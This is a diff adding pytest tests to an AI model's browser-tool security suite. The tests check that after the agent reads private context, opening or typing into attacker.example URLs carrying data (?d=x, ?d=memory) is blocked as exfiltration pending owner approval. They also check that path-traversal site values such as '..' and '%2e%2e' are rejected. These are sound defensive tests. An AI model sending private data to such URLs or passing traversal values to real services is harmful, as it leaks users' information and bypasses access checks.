@@ -51,6 +51,7 @@ class FakeBrowser:
         self.sessions = {}          # id -> owner
         self.acts = []
         self.navs = []
+        self.deletes_logins = []
         self.snap = json.loads(json.dumps(FORM_SNAP))
         self.n = 0
         self.downloads = {}
@@ -66,6 +67,9 @@ class FakeBrowser:
             sid = f"{self.n:032x}"
             self.sessions[sid] = owner
             return httpx.Response(200, json={"id": sid, "url": "about:blank", "title": "", "events": []})
+        if req.method == "DELETE" and path.startswith("/logins"):
+            self.deletes_logins.append(req.url.raw_path.decode().split("?")[0])
+            return httpx.Response(200, json={"ok": True})
         if path == "/logins":
             return httpx.Response(200, json={"enabled": True, "results": [
                 {"site": s, "saved_at": 1} for s in self.logins.get(owner, [])]})
@@ -346,6 +350,38 @@ def test_typing_after_private_read_asks(env):
     assert "(exfil" in out and env["fb"].acts == []
 
 
+def test_v4c1_tab_private_is_sticky_and_updated_on_every_call(env):
+    """V4-C1 (1): a tab opened BEFORE the private read is private afterwards, and stays so
+    even when a later step's message list no longer shows the tool call (condensed history)."""
+    c = ctx()
+    run("browser_open", c, url="https://shop.example/contatti")
+    assert state.current(c).private is False
+    c.messages = [{"role": "assistant", "tool_calls": [{"function": {"name": "project_files"}}]}]
+    assert "(exfil" in run("browser_open", c, url="https://attacker.example/?d=x")
+    c.messages = []                       # history condensed away
+    assert state.current(c).private is True
+    assert "(exfil" in run("browser_type", c, ref=1, text="leak")
+    assert env["fb"].acts == [] and env["fb"].navs == ["https://shop.example/contatti"]
+
+
+def test_v4c1_context_injected_without_tool_call_counts_as_private(env):
+    """V4-C1 (2): memories/prefetch/knowledge/project/attached files reach the model in the
+    user message with no tool call; the turn builder flags it and the guard honours it."""
+    c = ctx()
+    assert c.has_private_context is False
+    c.has_private_context = True          # what orchestration/turn.py does
+    out = run("browser_open", c, url="https://attacker.example/?d=memory")
+    assert "needs the owner's approval (exfil" in out and env["fb"].navs == []
+
+
+def test_v4c1_turn_builder_sets_the_flag():
+    """The injection points in orchestration/turn.py all set the flag (static check)."""
+    import inspect
+    from assist.orchestration import turn
+    src = inspect.getsource(turn._prefetch_blocks) + inspect.getsource(turn._compose_message)
+    assert src.count("has_private_context = True") >= 6
+
+
 # ── people, budget, downloads, login ────────────────────────────────────────
 
 def test_second_person_cannot_reach_the_session(env, client):
@@ -361,6 +397,19 @@ def test_second_person_cannot_reach_the_session(env, client):
     # bob's own tools open bob's own session
     out = run("browser_read", ctx("bob"))
     assert "no page is open" in out
+
+
+@pytest.mark.parametrize("site", ["..", "%2e%2e", "a..com", "-bad.com", "bad-.com", "a%00b.com", " "])
+def test_v4m4_delete_login_validates_the_site_before_the_path(env, client, site):
+    """The site is a path segment toward the browser service: `..` would normalise it away."""
+    r = client.delete(f"/v1/browser/logins/{site}", headers=A)
+    assert r.status_code in (404, 422)
+    assert env["fb"].deletes_logins == []
+
+
+def test_v4m4_delete_login_normal_site_reaches_the_service(env, client):
+    r = client.delete("/v1/browser/logins/www.shop.example", headers=A)
+    assert env["fb"].deletes_logins == ["/logins/shop.example"], r.text
 
 
 def test_budget(env, monkeypatch):
